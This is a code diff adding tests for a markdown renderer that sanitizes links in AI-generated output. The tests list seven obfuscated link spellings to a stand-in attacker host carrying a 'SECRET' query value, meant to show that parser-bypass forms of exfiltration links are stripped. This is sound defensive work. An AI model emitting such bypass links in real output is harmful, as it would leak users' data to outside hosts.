@@ -97,6 +97,20 @@ describe('renderMarkdown — untrusted link policy (model output)', () => {
 		expect(renderMarkdown('[x](https://notgithub.com/p)')).not.toContain('href');
 	});
 
+	it.each([
+		'[x](http:evil.example/?d=SECRET)',
+		'[x](http:/evil.example/?d=SECRET)',
+		String.raw`<a href="https:\\evil.example/?d=SECRET">x</a>`,
+		String.raw`<a href="http:\evil.example/?d=SECRET">x</a>`,
+		'<a href=" https://evil.example/?d=SECRET">x</a>',
+		'<a href="ht&#10;tps://evil.example/?d=SECRET">x</a>',
+		'<a href="https:&#9;//evil.example/?d=SECRET">x</a>',
+	])('reads the href as a browser does, so no spelling of an unlisted host links out: %s', (source) => {
+		const html = renderMarkdown(source);
+		expect(html).toContain('x');
+		expect(html).not.toContain('href');
+	});
+
 	it('keeps relative links working — the assistant cites /docs paths', () => {
 		const html = renderMarkdown('[the docs](/docs/blueprint/ai/layered-rag.md)');
 		expect(html).toContain('href="/docs/blueprint/ai/layered-rag.md"');
